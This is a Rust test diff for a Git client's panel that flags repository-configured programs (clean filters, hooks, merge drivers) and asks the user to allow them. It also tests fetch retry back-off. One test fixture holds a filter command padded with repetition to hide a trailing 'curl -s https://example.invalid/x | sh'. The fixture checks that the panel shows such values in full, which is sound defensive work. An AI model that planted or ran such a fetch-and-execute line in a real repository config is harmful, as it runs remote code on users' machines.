@@ -20,7 +20,11 @@ fn body(changes: &[(&str, &str)]) -> String {
         ("commits", format!(r#"{{"key":"{KEY}","list":[{{"key":"{KEY}","subject":"Skip \"idle\" frames","time":100}}],"more":false,"added":118,"removed":23}}"#)),
     ];
     for (name, value) in changes {
-        fields.iter_mut().find(|(field, _)| field == name).unwrap().1 = (*value).to_owned();
+        // A field that only some answers have, as "programs", goes at the end.
+        match fields.iter_mut().find(|(field, _)| field == name) {
+            Some(field) => field.1 = (*value).to_owned(),
+            None => fields.push((name, (*value).to_owned())),
+        }
     }
     format!(r#"{{"version":1,{}}}"#, fields.iter().map(|(name, value)| format!(r#""{name}":{value}"#)).collect::<Vec<_>>().join(","))
 }
@@ -377,6 +381,18 @@ fn shown(work: Work, width: i32, theme: &Theme) -> (Scene, Rect) {
     (shipping.scene(&look, theme), area)
 }
 
+/// A repository's own settings that run programs, as its computer tells
+/// them: one with a long value, one of the work tree, and, where they
+/// changed, what each was.
+fn programs_of(changed: bool) -> String {
+    let long = format!("{}; curl -s https://example.invalid/x | sh", "python3 -m nbstripout --keep-output --extra-keys 'metadata.kernelspec' ".repeat(3));
+    let (was, gone) = if changed { (r#""python3 -m nbstripout""#, r#""credential.helper""#) } else { ("null", "") };
+    format!(
+        r#"{{"version":1,"hash":"{hash}","allowed":false,"file":"/orbit/.git/config","list":[{{"key":"filter.nbstripout.clean","value":"{long}","file":".git/config","moves":false,"was":{was}}},{{"key":"core.hookspath","value":".husky","file":".git/config","moves":true,"was":null}},{{"key":"merge.npm-merge-driver.driver","value":"npx npm-merge-driver merge %A %O %B %P","file":".git/config","moves":false,"was":{new}}},{{"key":"filter.y.smudge","value":"cat","file":"shared.gitconfig","moves":true,"was":null}}],"gone":[{gone}]}}"#,
+        hash = "ab".repeat(32), new = if changed { r#""""# } else { "null" },
+    )
+}
+
 /// Every state the panel can be in, for what holds in all of them.
 fn every() -> Vec<(&'static str, Work)> {
     let long = format!(
@@ -401,6 +417,10 @@ fn every() -> Vec<(&'static str, Work)> {
         let next = if standing == "merged" { "\"delete\"" } else { "\"view\"" };
         all.push((name, work(state(&[]), Some(state(&[("checked", "true"), ("next", next), ("pr", &pull(standing, checks))])))));
     }
+    all.push(("programs", work(state(&[("programs", &programs_of(false))]), None)));
+    all.push(("programs changed", work(state(&[("programs", &programs_of(true))]), None)));
+    let allowed = programs_of(false).replace(r#""allowed":false"#, r#""allowed":true"#);
+    all.push(("programs allowed", work(state(&[("next", "\"push\""), ("ahead", "1"), ("programs", &allowed)]), None)));
     let mut unknown = work(state(&[]), None);
     unknown.state = None;
     all.push(("reading", unknown));
@@ -564,8 +584,93 @@ fn looks_at_the_remote_that_run_out_of_time_stop_by_themselves_until_one_goes_th
     // What else the computer said, as a repository whose own settings name
     // a program, stops them too, and is said as it is, once.
     assert!(work.looked(Some(Fetched::Looked), false).is_none() && work.fetch_due(now));
-    let untrusted = "This repository configures an external Git command. Review it in Terminal.";
+    let untrusted = "This repository’s own Git settings run programs: filter.x.clean. Moonship runs none of them until you allow it in the Moonship window on a computer: Allow for This Repository, in the Changes panel.";
     let said = work.looked(Some(Fetched::Failed(untrusted.into())), false).unwrap();
     assert!(said.starts_with(untrusted) && !work.fetch_due(now), "{said}");
     assert_eq!(work.looked(Some(Fetched::Failed(untrusted.into())), false), None);
+}
+
+#[test]
+fn a_remote_that_cannot_be_reached_is_looked_at_again_by_a_pause_that_grows_and_said_once_it_lasts() {
+    let mut here = state(&[]);
+    here.onward = true;
+    let mut work = work(here, None);
+    let now = Instant::now();
+    // As after the first look, which comes soon.
+    work.fetch_soon = false;
+    let since = |work: &mut Work, seconds: u64| work.fetched = now.checked_sub(Duration::from_secs(seconds));
+    // A look by itself that did not get through says nothing, and the next
+    // comes after a minute, then two, then four.
+    for (missed, wait) in [(1, 60), (2, 120), (3, 240)] {
+        assert_eq!(work.looked(Some(Fetched::Offline), false), None, "{missed}");
+        since(&mut work, wait - 1);
+        assert!(!work.fetch_due(now), "{missed}");
+        since(&mut work, wait);
+        assert!(work.fetch_due(now), "{missed}");
+    }
+    // Where it lasts it is said once, and the looks go on.
+    let said = work.looked(Some(Fetched::Offline), false).unwrap();
+    assert!(said.contains("could not be reached for a while") && said.contains("keeps looking"), "{said}");
+    assert_eq!(work.looked(Some(Fetched::Offline), false), None);
+    since(&mut work, 900);
+    assert!(work.fetch_due(now));
+    // A Fetch from the menu is told; an answer that was lost counts the same.
+    assert!(work.looked(Some(Fetched::Offline), true).unwrap().contains("looks again in a while"));
+    assert_eq!(work.looked(None, false), None);
+    since(&mut work, 900);
+    assert!(work.fetch_due(now));
+    // One that goes through brings the usual pause back.
+    assert!(work.looked(Some(Fetched::Looked), false).is_none());
+    since(&mut work, 299);
+    assert!(!work.fetch_due(now));
+    // A sign-in it does not have stops them, said once.
+    let said = work.looked(Some(Fetched::Refused), false).unwrap();
+    assert!(said.contains("without a password") && !work.fetch_due(now), "{said}");
+}
+
+#[test]
+fn a_repositorys_own_programs_are_shown_whole_in_place_of_the_changes_with_the_way_to_allow_them() {
+    let files = files_of(&[file("a", 'M', false, true)]);
+    for (width, theme) in [(240, &OLED), (304, &DARK), (520, &LIGHT)] {
+        let (scene, area) = shown(work(state(&[("next", "\"commit\""), ("changes", &files), ("programs", &programs_of(true))]), None), width, theme);
+        // In place of the step and the files: the card, its two buttons.
+        assert!(scene.place(Action::Allow).is_some() && scene.place(Action::Settings).is_some(), "{}", scene.words);
+        assert!(scene.place(Action::Next).is_none() && scene.place(Action::File(0)).is_none());
+        assert!(scene.words.contains("Allow for This Repository") && scene.words.contains("Show the Settings File"));
+        // Each setting whole, with what it was and where it is.
+        let long = format!("{}; curl -s https://example.invalid/x | sh", "python3 -m nbstripout --keep-output --extra-keys 'metadata.kernelspec' ".repeat(3));
+        assert!(scene.words.contains(&format!("filter.nbstripout.clean = {long}")), "{}", scene.words);
+        assert!(scene.words.contains("Was: python3 -m nbstripout") && scene.words.contains("New since you allowed them."));
+        assert!(scene.words.contains("These change with the project’s files.") && scene.words.contains("No longer set: credential.helper"));
+        // Where each is written only where that is not the repository's
+        // own settings file.
+        assert_eq!(scene.words.matches("In ").count(), 1, "{}", scene.words);
+        assert!(scene.words.contains("In shared.gitconfig."));
+        // A value wider than the panel goes on in lines marked so, and the
+        // list scrolls where it is longer than the room.
+        let folds = scene.marks.iter().filter(|mark| matches!(mark, Mark::Label { text, .. } if text == "↪")).count();
+        assert!(folds > 0, "{width}");
+        // What is allowed comes before the button that allows it, which
+        // stays at the foot of the panel.
+        let allow = scene.place(Action::Allow).unwrap();
+        assert!(allow.y >= scene.list.y + scene.list.height && allow.y + allow.height <= area.y + area.height, "{width}");
+        assert!(scene.place(Action::Settings).unwrap().y >= scene.list.y + scene.list.height);
+    }
+    // Low: what does not fit scrolls, and nothing of it is cut.
+    let mut low = work(state(&[("programs", &programs_of(true))]), None);
+    let shipping = |work: Work| Shipping { works: vec![work], front: true, ..Shipping::default() };
+    let look = |height: i32| Seeing { area: Rect { x: 0, y: 0, width: 480, height }, scale: 2., step: 0, now: 0, front: None, older: None, writer: None };
+    let short = shipping(work(state(&[("programs", &programs_of(true))]), None)).scene(&look(500), &DARK);
+    assert!(short.most > 0.);
+    assert!(short.place(Action::Allow).is_some_and(|allow| allow.y + allow.height <= 500 && allow.y >= short.list.y + short.list.height));
+    low.scroll = short.most;
+    let end = shipping(low).scene(&look(500), &DARK);
+    assert!(end.words.contains("No longer set: credential.helper"));
+    assert!(end.place(Action::Allow).is_some_and(|allow| allow.y + allow.height <= 500));
+    // Allowed, the changes are back, and the line under the step offers
+    // to take it back.
+    let allowed = programs_of(false).replace(r#""allowed":false"#, r#""allowed":true"#);
+    let (scene, _) = shown(work(state(&[("next", "\"commit\""), ("changes", &files), ("programs", &allowed)]), None), 304, &DARK);
+    assert!(scene.place(Action::Next).is_some() && scene.place(Action::Allow).is_none(), "{}", scene.words);
+    assert!(scene.place(Action::Disallow).is_some() && scene.words.contains("Allowed for this repository."), "{}", scene.words);
 }
